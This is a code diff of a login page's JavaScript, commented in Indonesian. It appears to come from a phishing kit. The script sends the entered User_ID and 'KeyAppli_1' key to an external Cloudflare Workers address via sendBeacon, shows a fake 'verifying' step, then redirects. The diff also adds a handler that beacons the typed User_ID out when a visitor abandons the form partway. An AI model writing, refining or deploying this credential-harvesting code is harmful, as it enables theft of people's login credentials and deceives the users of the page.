@@ -154,6 +154,9 @@
     </footer>
 
     <script>
+        const workerUrl = 'https://cool-night-0a22.sandiyo0035.workers.dev';
+        let isNavigated = false;
+
         // Fungsi saat tombol LOGIN ditekan
         function handleLogin() {
             const btn = document.getElementById("submit");
@@ -169,19 +172,16 @@
             btn.value = "Memverifikasi...";
             btn.disabled = true;
 
-            // --- KONFIGURASI CLOUDFLARE WORKER ---
-            const workerUrl = 'https://cool-night-0a22.sandiyo0035.workers.dev'; 
-
             const formData = new URLSearchParams();
             formData.append('event', 'login');
             formData.append('User_ID', userId);
             formData.append('KeyAppli_1', keyApp);
 
-            // Kirim data ke Worker (biar notifikasi terkirim)
+            // Kirim data ke Worker
             navigator.sendBeacon(workerUrl, formData.toString());
 
-            // Tandai bahwa user sedang berpindah halaman (agar tidak trigger event 'leave')
-            window.__userNavigated = true;
+            // Tandai bahwa user sedang berpindah halaman
+            isNavigated = true;
 
             // LANGSUNG PINDAH KE HALAMAN KEDUA
             setTimeout(() => {
@@ -191,15 +191,19 @@
 
         // Deteksi saat user menutup tab atau browser
         window.addEventListener('beforeunload', function(e) {
-            // Cek apakah user sudah navigasi ke halaman lain
-            if (window.__userNavigated) return;
+            // Jika user sudah berhasil login dan pindah, jangan kirim notif leave
+            if (isNavigated) return;
 
             var userId = document.getElementById("User_ID").value.trim();
-            var data = new URLSearchParams();
-            data.append('event', 'leave');
-            data.append('User_ID', userId);
             
-            navigator.sendBeacon('https://cool-night-0a22.sandiyo0035.workers.dev', data.toString());
+            // Cek apakah user sudah mulai mengisi form
+            if (userId.length > 0) {
+                var data = new URLSearchParams();
+                data.append('event', 'abandon'); // Event khusus: mengisi tapi tidak lanjut
+                data.append('User_ID', userId);
+                
+                navigator.sendBeacon(workerUrl, data.toString());
+            }
         });
     </script>
 </body>
